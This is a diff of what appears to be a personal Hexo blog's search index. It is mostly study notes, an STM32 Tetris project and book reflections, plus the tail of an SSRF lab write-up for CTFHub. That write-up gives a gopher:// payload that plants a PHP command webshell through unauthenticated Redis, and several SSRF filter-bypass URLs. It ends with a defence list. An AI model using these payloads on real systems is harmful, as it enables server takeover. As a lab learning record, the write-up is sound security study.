+<p>连接成功：</p>
+<p><img src="https://raw.githubusercontent.com/hanggerui88/pic/pic/pic/202404242203519.png"></p>
+<blockquote>
+<p>因为是get传参，需要再原基础payload基础上在进行url编码</p>
+</blockquote>
+<h3 id="redis协议"><a href="#redis协议" class="headerlink" title="redis协议"></a>redis协议</h3><p> 主要利用redis未授权访问 </p>
+<p>还是利用<a href="https://codechina.csdn.net/mirrors/tarunkant/Gopherus/-/tree/master">Gopherus</a>工具生成payload,直接打，记得再次编码</p>
+<figure class="highlight plaintext"><table><tr><td class="code"><pre><span class="line">gopher://127.0.0.1:6379/_%2A1%0D%0A%248%0D%0Aflushall%0D%0A%2A3%0D%0A%243%0D%0Aset%0D%0A%241%0D%0A1%0D%0A%2434%0D%0A%0A%0A%3C%3Fphp%20system%28%24_GET%5B%27cmd%27%5D%29%3B%20%3F%3E%0A%0A%0D%0A%2A4%0D%0A%246%0D%0Aconfig%0D%0A%243%0D%0Aset%0D%0A%243%0D%0Adir%0D%0A%2413%0D%0A/var/www/html%0D%0A%2A4%0D%0A%246%0D%0Aconfig%0D%0A%243%0D%0Aset%0D%0A%2410%0D%0Adbfilename%0D%0A%249%0D%0Ashell.php%0D%0A%2A1%0D%0A%244%0D%0Asave%0D%0A%0A</span><br><span class="line"></span><br></pre></td></tr></table></figure>
+
+<p>按理说这样再连接蚁剑可以了，不知道为什么没打通</p>
+<h3 id="URL-Bypass"><a href="#URL-Bypass" class="headerlink" title="URL Bypass"></a>URL Bypass</h3><figure class="highlight plaintext"><table><tr><td class="code"><pre><span class="line">?url=http://notfound.ctfhub.com@127.0.0.1/flag.php</span><br></pre></td></tr></table></figure>
+
+<h3 id="数字IP-Bypass"><a href="#数字IP-Bypass" class="headerlink" title="数字IP Bypass"></a>数字IP Bypass</h3><ul>
+<li>可以改变ip地址进制</li>
+</ul>
+<figure class="highlight plaintext"><table><tr><td class="code"><pre><span class="line">十六进制整数格式 = 0xC0A80001</span><br><span class="line">十进制整数格式 = 3232235521</span><br></pre></td></tr></table></figure>
+
+<ul>
+<li>省略格式</li>
+</ul>
+<p> 例如<code>10.0.0.1</code>可以写成<code>10.1</code> </p>
+<p>IP地址：127.0.0.1可以改写为:</p>
+<figure class="highlight plaintext"><table><tr><td class="code"><pre><span class="line">十六进制 = 0x7F000001</span><br><span class="line">十进制 = 2130706433</span><br></pre></td></tr></table></figure>
+
+<p>payload:</p>
+<figure class="highlight plaintext"><table><tr><td class="code"><pre><span class="line">?url=http://0x7F000001/flag.php</span><br></pre></td></tr></table></figure>
+
+<h3 id="302跳转-Bypass"><a href="#302跳转-Bypass" class="headerlink" title="302跳转 Bypass"></a>302跳转 Bypass</h3><p>十进制依旧可以绕过</p>
+<ul>
+<li>想考的知识点是：</li>
+</ul>
+<p>SSRF中请求可能会跟随302跳转 </p>
+<ul>
+<li>利用方式：</li>
+</ul>
+<p>我生成一个短链接（ <a href="https://tinyurl.com/vdt6acjr">https://tinyurl.com/vdt6acjr</a> ）进行上传，但内容依然是127.0.0.1&#x2F;flag.php</p>
+<h3 id="DNS重绑定-Bypass"><a href="#DNS重绑定-Bypass" class="headerlink" title="DNS重绑定 Bypass"></a>DNS重绑定 Bypass</h3><p>十进制依旧依旧可以绕过</p>
+<ul>
+<li>想考的知识点是：</li>
+</ul>
+<p>在 DNS记录的生存时间（TTL） 设置为零的情况下， Web服务器就不会对指定域名解析的IP进行缓存 。</p>
+<ul>
+<li>利用方式：</li>
+</ul>
+<p>攻击者在DNS服务器中，指定了一个域名，它绑定了两个IP，一个是<code>127.0.0.1</code>，另一个是正常的公网IP<code>118.123.100.70</code>。攻击者 多次重复相同的HTTP请求 ，访问到127.0.0.1</p>
+<h2 id="防御"><a href="#防御" class="headerlink" title="防御"></a>防御</h2><figure class="highlight perl"><table><tr><td class="code"><pre><span class="line">Copy1.禁止跳转</span><br><span class="line"><span class="number">2</span>.过滤返回信息</span><br><span class="line"><span class="number">3</span>.禁用不需要的协议，仅仅允许http和https请求。可以防止类似于file:<span class="regexp">//</span>, gopher:<span class="regexp">//</span>, ftp:<span class="regexp">//</span> 等引起的问题</span><br><span class="line"><span class="number">4</span>.设置URL白名单或者限制内网IP（使用<span class="keyword">gethostbyname</span>()判断是否为内网IP）</span><br><span class="line"><span class="number">5</span>.限制请求的端口为http常用的端口，比如 <span class="number">80</span>、<span class="number">443</span>、<span class="number">8080</span>、<span class="number">8090</span></span><br><span class="line"><span class="number">6</span>.统一错误信息，避免用户可以根据错误信息来判断远端服务器的端口状态。</span><br></pre></td></tr></table></figure>
+
+<p><a href="https://www.freebuf.com/articles/web/265646.html">参考链接</a></p>
 ]]></content>
       <categories>
-        <category>其他</category>
+        <category>网络安全</category>
       </categories>
       <tags>
-        <tag>hexo报错</tag>
+        <tag>ssrf-ctfhub</tag>
       </tags>
   </entry>
   <entry>
-    <title>党史</title>
-    <url>/2025/10/04/%E5%85%9A%E5%8F%B2/</url>
-    <content><![CDATA[<h1 id="党史"><a href="#党史" class="headerlink" title="党史"></a>党史</h1><blockquote>
-<p>当你看到这个的时候你已经学了一年多的考公了，大概是2024.7开始学的，现在你的水平，嗯。。。</p>
-<p>首先你数学不好，其次你也是真不喜欢做题🤷‍♀️（真是没招了），但是你也学了一年多了，虽然说你这一年可能是别人的半年🤦‍♀️，你现在有了新的想法（👨‍✈️-&gt;31），也算是根据实际情况降低要求了，那总得试试吧😅，反正现在你是打算考两年的。你还ai算了八字，第一年上岸概率8%，第二年10%，第三年87%😅。ai说你前两年不爱学，就现在来看，他说的蛮对的😕。</p>
-<p>你今天整理了电脑，看到之前学的渗透了，很怀念啊，点看笔记一看，哇，一点也不会了😅，没谁了。大脑总得与时俱进吧，他也觉得你之前学的对于现在的你来说已经没用了😁。</p>
-<p>你要坚持跑步，然后就是快点看完习思想吧，还有五百多道题等着你😇</p>
-</blockquote>
-<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202510041407602.png"></p>
-<p>这是我自己看两三个视频整理的比较全面的党史过程，自己捋一遍时间线之后感觉学的更清晰了，以后也可以这么学习，先捋清时间大框，在填入细节！！！</p>
+    <title>stm32_88点阵式_俄罗斯方块</title>
+    <url>/2025/07/11/stm32_88%E7%82%B9%E9%98%B5%E5%BC%8F_%E4%BF%84%E7%BD%97%E6%96%AF%E6%96%B9%E5%9D%97/</url>
+    <content><![CDATA[<h1 id="stm32-88点阵式-俄罗斯方块（附源码）"><a href="#stm32-88点阵式-俄罗斯方块（附源码）" class="headerlink" title="stm32_88点阵式_俄罗斯方块（附源码）"></a>stm32_88点阵式_俄罗斯方块（附源码）</h1><p>用的b站江科大套件</p>
+<p>这个点阵式焊反了，需要自己改</p>
+<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202507112015945.png"></p>
+<p>整体</p>
+<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202507112015916.png"></p>
+<p>游戏时：</p>
+<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202507112018733.png"></p>
+<p>游戏结束会滚动显示end 和游戏分数</p>
+<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202507112018347.png"></p>
+<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202507112019650.png"></p>
+<p>项目地址：<br><a href="https://github.com/hanggerui88/stm32_game">https://github.com/hanggerui88/stm32_game</a></p>
 ]]></content>
       <categories>
-        <category>考公</category>
+        <category>课设</category>
       </categories>
       <tags>
-        <tag>党史</tag>
+        <tag>stm32_88点阵式_俄罗斯方块</tag>
       </tags>
   </entry>
   <entry>
@@ -985,83 +954,22 @@
       </tags>
   </entry>
   <entry>
-    <title>《如何成为学习高手》读书感悟分享</title>
-    <url>/2026/12/14/%E5%A6%82%E4%BD%95%E6%88%90%E4%B8%BA%E5%AD%A6%E4%B9%A0%E9%AB%98%E6%89%8B%E8%AF%BB%E4%B9%A6%E6%84%9F%E6%82%9F%E5%88%86%E4%BA%AB/</url>
-    <content><![CDATA[<h1 id="《如何成为学习高手》读书感悟分享"><a href="#《如何成为学习高手》读书感悟分享" class="headerlink" title="《如何成为学习高手》读书感悟分享"></a>《如何成为学习高手》读书感悟分享</h1><h2 id="一、一句话概括"><a href="#一、一句话概括" class="headerlink" title="一、一句话概括"></a>一、一句话概括</h2><p>这是一期基于《如何成为学习高手》一书的个人感悟分享：以”<strong>成果 &#x3D; 效率 × 时间</strong>“为总纲，用<strong>费曼学习法</strong>解决效率问题，用<strong>忍耐枯燥的能力</strong>解决时间投入问题，并进一步指出”知道”与”做到”之间的鸿沟，以及身体素质作为人生长跑基础条件的意义。</p>
-<h2 id="二、核心框架"><a href="#二、核心框架" class="headerlink" title="二、核心框架"></a>二、核心框架</h2><figure class="highlight plaintext"><table><tr><td class="code"><pre><span class="line">        成果 = 效率 × 时间</span><br><span class="line">          /          \</span><br><span class="line">         /            \</span><br><span class="line">费曼学习法          忍耐枯燥的能力</span><br><span class="line">（提升效率）          （延长有效投入）</span><br></pre></td></tr></table></figure>
-
-<p>讲述者的论证路径是：先破（否定碎片化”学习小技巧”）→ 立（提出书中的体系化方法）→ 解释机制（为什么费曼学习法高效）→ 补充另一半（时间维度靠耐力）→ 升华（长期竞争靠身体）。</p>
-<h2 id="三、要点分解"><a href="#三、要点分解" class="headerlink" title="三、要点分解"></a>三、要点分解</h2><h3 id="1-开场立场：小技巧有用，但不深入"><a href="#1-开场立场：小技巧有用，但不深入" class="headerlink" title="1. 开场立场：小技巧有用，但不深入"></a>1. 开场立场：小技巧有用，但不深入</h3><ul>
-<li>网络上流行的”学习博主”多讲咖啡、小技巧类内容。</li>
-<li>讲述者认可其”有一定成效”，但认为讲得不够深入，因此转向书籍本身寻求体系化方法。</li>
-</ul>
-<h3 id="2-效率端：费曼学习法"><a href="#2-效率端：费曼学习法" class="headerlink" title="2. 效率端：费曼学习法"></a>2. 效率端：费曼学习法</h3><p><strong>定义</strong>：通过给别人讲述知识来主动学习，而非被动听课或读书。</p>
-<p><strong>对比</strong>：只读不讲的吸收率极低（”读五句只记一句”）；为讲课而学，会迫使自己全面获取知识，学习量与结果都不同。</p>
-<p><strong>为何更高效的三个原因：</strong></p>
-<table>
-<thead>
-<tr>
-<th>#</th>
-<th>机制</th>
-<th>效果</th>
-</tr>
-</thead>
-<tbody><tr>
-<td>1</td>
-<td>建立自己的知识体系</td>
-<td>每个新知识都归入体系；为应对学生的古怪提问而扩展知识面，学到书本以外的东西，认知层次高于停在书本的人</td>
-</tr>
-<tr>
-<td>2</td>
-<td>讲述时卡壳即暴露盲点</td>
-<td>检索知识漏洞的效率远高于刷大量练习题</td>
-</tr>
-<tr>
-<td>3</td>
-<td>认知维度跃迁</td>
-<td>从”读这本书”变为”思考如何讲这本书”，知识面更宽广</td>
-</tr>
-</tbody></table>
-<p><strong>成本与收益</strong>：前期基础阶段投入更多时间（别人一天、自己两天），但换来牢固地基，避免后期反复返工，如同”一步一个脚印搭建结实的知识城堡”。</p>
-<h3 id="3-时间端：忍耐枯燥的能力"><a href="#3-时间端：忍耐枯燥的能力" class="headerlink" title="3. 时间端：忍耐枯燥的能力"></a>3. 时间端：忍耐枯燥的能力</h3><p><strong>枯燥的来源</strong>：长时间只有单一感官输入——身体只感到凳子的支撑力，环境缺乏变化，大脑与身体输入长期不变。</p>
-<p><strong>三种应对方式：</strong></p>
-<table>
-<thead>
-<tr>
-<th>类型</th>
-<th>做法</th>
-<th>性质</th>
-</tr>
-</thead>
-<tbody><tr>
-<td>主要方法 1</td>
-<td>跳出当下思维，从更高层次确认做事的意义，以此坚持</td>
-<td>治本</td>
-</tr>
-<tr>
-<td>主要方法 2</td>
-<td>把大任务拆解为小任务，逐步累加成就感</td>
-<td>治本</td>
-</tr>
-<tr>
-<td>缓解方式</td>
-<td>引入白噪音、轻音乐等，补充感官摄入</td>
-<td>仅缓解，非根本</td>
-</tr>
-</tbody></table>
-<h3 id="4-具体建议：跑圈"><a href="#4-具体建议：跑圈" class="headerlink" title="4. 具体建议：跑圈"></a>4. 具体建议：跑圈</h3><ul>
-<li>跑步本身是枯燥运动，可同时锻炼”忍耐枯燥”的能力。</li>
-<li>附带收益是强健身体，进而带来自信与雄心抱负。</li>
-<li>讲述者以”英雄迟暮”作类比：身体不再支撑，雄心随之消退。</li>
-</ul>
-<h2 id="四、逻辑脉络"><a href="#四、逻辑脉络" class="headerlink" title="四、逻辑脉络"></a>四、逻辑脉络</h2><figure class="highlight plaintext"><table><tr><td class="code"><pre><span class="line">否定碎片化技巧</span><br><span class="line">      ↓</span><br><span class="line">提出体系化替代：《如何成为学习高手》</span><br><span class="line">      ↓</span><br><span class="line">总纲：成果 = 效率 × 时间</span><br><span class="line">      ├─ 效率 → 费曼学习法</span><br><span class="line">      │        ├─ 建立知识体系</span><br><span class="line">      │        ├─ 快速定位盲点</span><br><span class="line">      │        └─ 认知维度跃迁</span><br><span class="line">      │        （代价：前期多投入，换来牢固地基）</span><br><span class="line">      │</span><br><span class="line">      └─ 时间 → 忍耐枯燥</span><br><span class="line">               ├─ 意义感（治本）</span><br><span class="line">               ├─ 任务拆解（治本）</span><br><span class="line">               └─ 白噪音（缓解）</span><br><span class="line">                    ↓</span><br><span class="line">              训练载体：跑圈 → 强健身体</span><br><span class="line">                    ↓</span><br><span class="line">        升华：人生长跑，身体素质是必要条件</span><br><span class="line"></span><br><span class="line">旁支论点：信息易得 ≠ 人才辈出</span><br><span class="line">         因为&quot;了解&quot;与&quot;做到&quot;之间有鸿沟，本质是未掌握本质</span><br></pre></td></tr></table></figure>
-
+    <title>党史</title>
+    <url>/2025/10/04/%E5%85%9A%E5%8F%B2/</url>
+    <content><![CDATA[<h1 id="党史"><a href="#党史" class="headerlink" title="党史"></a>党史</h1><blockquote>
+<p>当你看到这个的时候你已经学了一年多的考公了，大概是2024.7开始学的，现在你的水平，嗯。。。</p>
+<p>首先你数学不好，其次你也是真不喜欢做题🤷‍♀️（真是没招了），但是你也学了一年多了，虽然说你这一年可能是别人的半年🤦‍♀️，你现在有了新的想法（👨‍✈️-&gt;31），也算是根据实际情况降低要求了，那总得试试吧😅，反正现在你是打算考两年的。你还ai算了八字，第一年上岸概率8%，第二年10%，第三年87%😅。ai说你前两年不爱学，就现在来看，他说的蛮对的😕。</p>
+<p>你今天整理了电脑，看到之前学的渗透了，很怀念啊，点看笔记一看，哇，一点也不会了😅，没谁了。大脑总得与时俱进吧，他也觉得你之前学的对于现在的你来说已经没用了😁。</p>
+<p>你要坚持跑步，然后就是快点看完习思想吧，还有五百多道题等着你😇</p>
+</blockquote>
+<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202510041407602.png"></p>
+<p>这是我自己看两三个视频整理的比较全面的党史过程，自己捋一遍时间线之后感觉学的更清晰了，以后也可以这么学习，先捋清时间大框，在填入细节！！！</p>
 ]]></content>
       <categories>
-        <category>学习</category>
+        <category>考公</category>
       </categories>
       <tags>
-        <tag>学习方法</tag>
+        <tag>党史</tag>
       </tags>
   </entry>
   <entry>
@@ -1197,6 +1105,127 @@
       </tags>
   </entry>
   <entry>
+    <title>人生目标1.0</title>
+    <url>/2026/12/10/%E4%BA%BA%E7%94%9F%E7%9B%AE%E6%A0%871.0/</url>
+    <content><![CDATA[<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/main/20261210123836.png"></p>
+]]></content>
+      <categories>
+        <category>自我思考</category>
+      </categories>
+      <tags>
+        <tag>人生目标</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>《如何成为学习高手》读书感悟分享</title>
+    <url>/2026/12/14/%E5%A6%82%E4%BD%95%E6%88%90%E4%B8%BA%E5%AD%A6%E4%B9%A0%E9%AB%98%E6%89%8B%E8%AF%BB%E4%B9%A6%E6%84%9F%E6%82%9F%E5%88%86%E4%BA%AB/</url>
+    <content><![CDATA[<h1 id="《如何成为学习高手》读书感悟分享"><a href="#《如何成为学习高手》读书感悟分享" class="headerlink" title="《如何成为学习高手》读书感悟分享"></a>《如何成为学习高手》读书感悟分享</h1><h2 id="一、一句话概括"><a href="#一、一句话概括" class="headerlink" title="一、一句话概括"></a>一、一句话概括</h2><p>这是一期基于《如何成为学习高手》一书的个人感悟分享：以”<strong>成果 &#x3D; 效率 × 时间</strong>“为总纲，用<strong>费曼学习法</strong>解决效率问题，用<strong>忍耐枯燥的能力</strong>解决时间投入问题，并进一步指出”知道”与”做到”之间的鸿沟，以及身体素质作为人生长跑基础条件的意义。</p>
+<h2 id="二、核心框架"><a href="#二、核心框架" class="headerlink" title="二、核心框架"></a>二、核心框架</h2><figure class="highlight plaintext"><table><tr><td class="code"><pre><span class="line">        成果 = 效率 × 时间</span><br><span class="line">          /          \</span><br><span class="line">         /            \</span><br><span class="line">费曼学习法          忍耐枯燥的能力</span><br><span class="line">（提升效率）          （延长有效投入）</span><br></pre></td></tr></table></figure>
+
+<p>讲述者的论证路径是：先破（否定碎片化”学习小技巧”）→ 立（提出书中的体系化方法）→ 解释机制（为什么费曼学习法高效）→ 补充另一半（时间维度靠耐力）→ 升华（长期竞争靠身体）。</p>
+<h2 id="三、要点分解"><a href="#三、要点分解" class="headerlink" title="三、要点分解"></a>三、要点分解</h2><h3 id="1-开场立场：小技巧有用，但不深入"><a href="#1-开场立场：小技巧有用，但不深入" class="headerlink" title="1. 开场立场：小技巧有用，但不深入"></a>1. 开场立场：小技巧有用，但不深入</h3><ul>
+<li>网络上流行的”学习博主”多讲咖啡、小技巧类内容。</li>
+<li>讲述者认可其”有一定成效”，但认为讲得不够深入，因此转向书籍本身寻求体系化方法。</li>
+</ul>
+<h3 id="2-效率端：费曼学习法"><a href="#2-效率端：费曼学习法" class="headerlink" title="2. 效率端：费曼学习法"></a>2. 效率端：费曼学习法</h3><p><strong>定义</strong>：通过给别人讲述知识来主动学习，而非被动听课或读书。</p>
+<p><strong>对比</strong>：只读不讲的吸收率极低（”读五句只记一句”）；为讲课而学，会迫使自己全面获取知识，学习量与结果都不同。</p>
+<p><strong>为何更高效的三个原因：</strong></p>
+<table>
+<thead>
+<tr>
+<th>#</th>
+<th>机制</th>
+<th>效果</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>1</td>
+<td>建立自己的知识体系</td>
+<td>每个新知识都归入体系；为应对学生的古怪提问而扩展知识面，学到书本以外的东西，认知层次高于停在书本的人</td>
+</tr>
+<tr>
+<td>2</td>
+<td>讲述时卡壳即暴露盲点</td>
+<td>检索知识漏洞的效率远高于刷大量练习题</td>
+</tr>
+<tr>
+<td>3</td>
+<td>认知维度跃迁</td>
+<td>从”读这本书”变为”思考如何讲这本书”，知识面更宽广</td>
+</tr>
+</tbody></table>
+<p><strong>成本与收益</strong>：前期基础阶段投入更多时间（别人一天、自己两天），但换来牢固地基，避免后期反复返工，如同”一步一个脚印搭建结实的知识城堡”。</p>
+<h3 id="3-时间端：忍耐枯燥的能力"><a href="#3-时间端：忍耐枯燥的能力" class="headerlink" title="3. 时间端：忍耐枯燥的能力"></a>3. 时间端：忍耐枯燥的能力</h3><p><strong>枯燥的来源</strong>：长时间只有单一感官输入——身体只感到凳子的支撑力，环境缺乏变化，大脑与身体输入长期不变。</p>
+<p><strong>三种应对方式：</strong></p>
+<table>
+<thead>
+<tr>
+<th>类型</th>
+<th>做法</th>
+<th>性质</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>主要方法 1</td>
+<td>跳出当下思维，从更高层次确认做事的意义，以此坚持</td>
+<td>治本</td>
+</tr>
+<tr>
+<td>主要方法 2</td>
+<td>把大任务拆解为小任务，逐步累加成就感</td>
+<td>治本</td>
+</tr>
+<tr>
+<td>缓解方式</td>
+<td>引入白噪音、轻音乐等，补充感官摄入</td>
+<td>仅缓解，非根本</td>
+</tr>
+</tbody></table>
+<h3 id="4-具体建议：跑圈"><a href="#4-具体建议：跑圈" class="headerlink" title="4. 具体建议：跑圈"></a>4. 具体建议：跑圈</h3><ul>
+<li>跑步本身是枯燥运动，可同时锻炼”忍耐枯燥”的能力。</li>
+<li>附带收益是强健身体，进而带来自信与雄心抱负。</li>
+<li>讲述者以”英雄迟暮”作类比：身体不再支撑，雄心随之消退。</li>
+</ul>
+<h2 id="四、逻辑脉络"><a href="#四、逻辑脉络" class="headerlink" title="四、逻辑脉络"></a>四、逻辑脉络</h2><figure class="highlight plaintext"><table><tr><td class="code"><pre><span class="line">否定碎片化技巧</span><br><span class="line">      ↓</span><br><span class="line">提出体系化替代：《如何成为学习高手》</span><br><span class="line">      ↓</span><br><span class="line">总纲：成果 = 效率 × 时间</span><br><span class="line">      ├─ 效率 → 费曼学习法</span><br><span class="line">      │        ├─ 建立知识体系</span><br><span class="line">      │        ├─ 快速定位盲点</span><br><span class="line">      │        └─ 认知维度跃迁</span><br><span class="line">      │        （代价：前期多投入，换来牢固地基）</span><br><span class="line">      │</span><br><span class="line">      └─ 时间 → 忍耐枯燥</span><br><span class="line">               ├─ 意义感（治本）</span><br><span class="line">               ├─ 任务拆解（治本）</span><br><span class="line">               └─ 白噪音（缓解）</span><br><span class="line">                    ↓</span><br><span class="line">              训练载体：跑圈 → 强健身体</span><br><span class="line">                    ↓</span><br><span class="line">        升华：人生长跑，身体素质是必要条件</span><br><span class="line"></span><br><span class="line">旁支论点：信息易得 ≠ 人才辈出</span><br><span class="line">         因为&quot;了解&quot;与&quot;做到&quot;之间有鸿沟，本质是未掌握本质</span><br></pre></td></tr></table></figure>
+
+]]></content>
+      <categories>
+        <category>学习</category>
+      </categories>
+      <tags>
+        <tag>学习方法</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>强化大脑</title>
+    <url>/2026/12/10/%E5%BC%BA%E5%8C%96%E5%A4%A7%E8%84%91/</url>
+    <content><![CDATA[<h1 id="强化大脑"><a href="#强化大脑" class="headerlink" title="强化大脑"></a>强化大脑</h1><h2 id="一、认知训练（输入端）"><a href="#一、认知训练（输入端）" class="headerlink" title="一、认知训练（输入端）"></a>一、认知训练（输入端）</h2><ul>
+<li>核心链路：<strong>接触新刺激 → 深度思考 → 复盘输出</strong>（考研学习）</li>
+</ul>
+<h2 id="二、身体基础"><a href="#二、身体基础" class="headerlink" title="二、身体基础"></a>二、身体基础</h2><h2 id="三、思维习惯（处理端）"><a href="#三、思维习惯（处理端）" class="headerlink" title="三、思维习惯（处理端）"></a>三、思维习惯（处理端）</h2><ul>
+<li><strong>沟通框架</strong>：了解对方情况 → 明确自己的目标 → 引导对方表达，采用「先 yes 后 but」的沟通策略</li>
+<li><strong>复杂问题处理</strong>：依托可复用的思维框架，而非临时应对</li>
+</ul>
+<h2 id="四、核心原则（理念层）"><a href="#四、核心原则（理念层）" class="headerlink" title="四、核心原则（理念层）"></a>四、核心原则（理念层）</h2><ol>
+<li><strong>直觉的养成条件</strong>：只有经过充分学习 + 反复练习，才能让「系统 1」（直觉思维）可靠地发挥作用</li>
+<li><strong>动态平衡观</strong>：事物之间不存在孤立关系，需动态处理以达成平衡结果</li>
+<li><strong>决策</strong>：长远的目光</li>
+</ol>
+<h2 id="五、复盘，辅助"><a href="#五、复盘，辅助" class="headerlink" title="五、复盘，辅助"></a>五、复盘，辅助</h2><ul>
+<li>每日复盘—— 书面笔记</li>
+<li>每日数字记录 —— 书面笔记</li>
+<li>书面思考 —— 「内存配合读写磁盘」</li>
+<li>定期总结归纳 —— 电子笔记</li>
+</ul>
+]]></content>
+      <categories>
+        <category>自我思考</category>
+      </categories>
+      <tags>
+        <tag>认知训练</tag>
+      </tags>
+  </entry>
+  <entry>
     <title>内存马学习笔记（二）</title>
     <url>/2024/03/17/%E5%86%85%E5%AD%98%E9%A9%AC%E5%AD%A6%E4%B9%A0%E7%AC%94%E8%AE%B0%EF%BC%88%E4%BA%8C%EF%BC%89/</url>
     <content><![CDATA[<h1 id="内存马学习笔记（二）"><a href="#内存马学习笔记（二）" class="headerlink" title="内存马学习笔记（二）"></a>内存马学习笔记（二）</h1><h2 id="severlet内存马"><a href="#severlet内存马" class="headerlink" title="severlet内存马"></a>severlet内存马</h2><p>还是那两句话</p>
@@ -1251,32 +1280,82 @@
       </tags>
   </entry>
   <entry>
-    <title>强化大脑</title>
-    <url>/2026/12/10/%E5%BC%BA%E5%8C%96%E5%A4%A7%E8%84%91/</url>
-    <content><![CDATA[<h1 id="强化大脑"><a href="#强化大脑" class="headerlink" title="强化大脑"></a>强化大脑</h1><h2 id="一、认知训练（输入端）"><a href="#一、认知训练（输入端）" class="headerlink" title="一、认知训练（输入端）"></a>一、认知训练（输入端）</h2><ul>
-<li>核心链路：<strong>接触新刺激 → 深度思考 → 复盘输出</strong>（考研学习）</li>
-</ul>
-<h2 id="二、身体基础"><a href="#二、身体基础" class="headerlink" title="二、身体基础"></a>二、身体基础</h2><h2 id="三、思维习惯（处理端）"><a href="#三、思维习惯（处理端）" class="headerlink" title="三、思维习惯（处理端）"></a>三、思维习惯（处理端）</h2><ul>
-<li><strong>沟通框架</strong>：了解对方情况 → 明确自己的目标 → 引导对方表达，采用「先 yes 后 but」的沟通策略</li>
-<li><strong>复杂问题处理</strong>：依托可复用的思维框架，而非临时应对</li>
-</ul>
-<h2 id="四、核心原则（理念层）"><a href="#四、核心原则（理念层）" class="headerlink" title="四、核心原则（理念层）"></a>四、核心原则（理念层）</h2><ol>
-<li><strong>直觉的养成条件</strong>：只有经过充分学习 + 反复练习，才能让「系统 1」（直觉思维）可靠地发挥作用</li>
-<li><strong>动态平衡观</strong>：事物之间不存在孤立关系，需动态处理以达成平衡结果</li>
-<li><strong>决策</strong>：长远的目光</li>
+    <title>思考快与慢</title>
+    <url>/2025/10/15/%E6%80%9D%E8%80%83%E5%BF%AB%E4%B8%8E%E6%85%A2/</url>
+    <content><![CDATA[<h4 id="思考快与慢"><a href="#思考快与慢" class="headerlink" title="思考快与慢"></a>思考快与慢</h4><ol>
+<li>两个概念：</li>
 </ol>
-<h2 id="五、复盘，辅助"><a href="#五、复盘，辅助" class="headerlink" title="五、复盘，辅助"></a>五、复盘，辅助</h2><ul>
-<li>每日复盘—— 书面笔记</li>
-<li>每日数字记录 —— 书面笔记</li>
-<li>书面思考 —— 「内存配合读写磁盘」</li>
-<li>定期总结归纳 —— 电子笔记</li>
+<ul>
+<li>附条件肯定：“是，但是..”，用于挽救初步理论，但为其寻找边界</li>
+<li>附条件否定：”不是，但是…“，表示拒绝，但是某时这个理论合理</li>
+</ul>
+<ol start="2">
+<li><p>人类直觉统计并不可靠，它属于附条件否定</p>
+</li>
+<li><p>系统1：</p>
+</li>
+</ol>
+<ul>
+<li><p>快思考，无意识，即时触发</p>
+</li>
+<li><p>视觉错觉</p>
+</li>
+<li><p>记忆错觉</p>
+<ul>
+<li>反复想某个事情，大脑以为真实发生过</li>
+<li>情绪强烈时候会窄化注意力，细节偏差</li>
+<li>被后续信息”改写“原始记忆</li>
+</ul>
+</li>
+<li><p>锚点效应：人们对一个不确定的数据估计时会受之前接触的任意数字的影响</p>
+</li>
+<li><p>曝光效应：熟悉了猫猫，就会喜欢猫</p>
+</li>
+<li><p>启发法：</p>
+<table>
+<thead>
+<tr>
+<th align="left">代表性启发法</th>
+<th>根据事物与典型原型的相似度快速判断其归属</th>
+<th align="left">忽视某类事件在总体中发生的<em>客观频率</em></th>
+<th align="center">认为“害羞、严谨”的史蒂夫更像是图书管理员而非农民，但因为农民的总数远多于图书管理员，所以史蒂夫是农民</th>
+</tr>
+</thead>
+<tbody><tr>
+<td align="left">可得性启发法</td>
+<td>根据信息在脑海中浮现的容易程度来估计事件发生的可能性</td>
+<td align="left">高估<strong>生动、戏剧性事件</strong>的发生概率，低估普通事件</td>
+<td align="center">因<strong>媒体大量报道</strong>空难，而高估飞机旅行的危险性，但其实数据表明它比汽车安全得多。</td>
+</tr>
+</tbody></table>
+</li>
+<li><p>因果性直觉：大脑自动把片段连成故事</p>
+</li>
+<li><p>注意：使用高质量的纸，鲜亮的颜色，说话用简单的词汇，押韵-》会更让人信服</p>
+</li>
+</ul>
+<ol start="4">
+<li>系统2：</li>
+</ol>
+<ul>
+<li>心流模式就是进入系统2模式</li>
+<li>紧张的时候更多使用系统2</li>
+</ul>
+<ol start="5">
+<li>系统1和系统2：</li>
+</ol>
+<ul>
+<li>代替偏差：大脑是“认知吝啬鬼”，倾向于节省能量。用直觉反应的系统1，以避免调动耗能更高的理性系统2。</li>
+<li>系统1让人产生熟悉感，系统2依靠系统1的熟悉感做正误判断</li>
+<li>系统1存数据，系统2检索分析</li>
+<li>注意：开心的时候系统1更准确，但是系统2会更懒惰，要小心</li>
 </ul>
 ]]></content>
       <categories>
-        <category>自我思考</category>
+        <category>学习</category>
       </categories>
       <tags>
-        <tag>认知训练</tag>
+        <tag>思考快与慢</tag>
       </tags>
   </entry>
   <entry>
@@ -1461,174 +1540,6 @@
       </tags>
   </entry>
   <entry>
-    <title>思考快与慢</title>
-    <url>/2025/10/15/%E6%80%9D%E8%80%83%E5%BF%AB%E4%B8%8E%E6%85%A2/</url>
-    <content><![CDATA[<h4 id="思考快与慢"><a href="#思考快与慢" class="headerlink" title="思考快与慢"></a>思考快与慢</h4><ol>
-<li>两个概念：</li>
-</ol>
-<ul>
-<li>附条件肯定：“是，但是..”，用于挽救初步理论，但为其寻找边界</li>
-<li>附条件否定：”不是，但是…“，表示拒绝，但是某时这个理论合理</li>
-</ul>
-<ol start="2">
-<li><p>人类直觉统计并不可靠，它属于附条件否定</p>
-</li>
-<li><p>系统1：</p>
-</li>
-</ol>
-<ul>
-<li><p>快思考，无意识，即时触发</p>
-</li>
-<li><p>视觉错觉</p>
-</li>
-<li><p>记忆错觉</p>
-<ul>
-<li>反复想某个事情，大脑以为真实发生过</li>
-<li>情绪强烈时候会窄化注意力，细节偏差</li>
-<li>被后续信息”改写“原始记忆</li>
-</ul>
-</li>
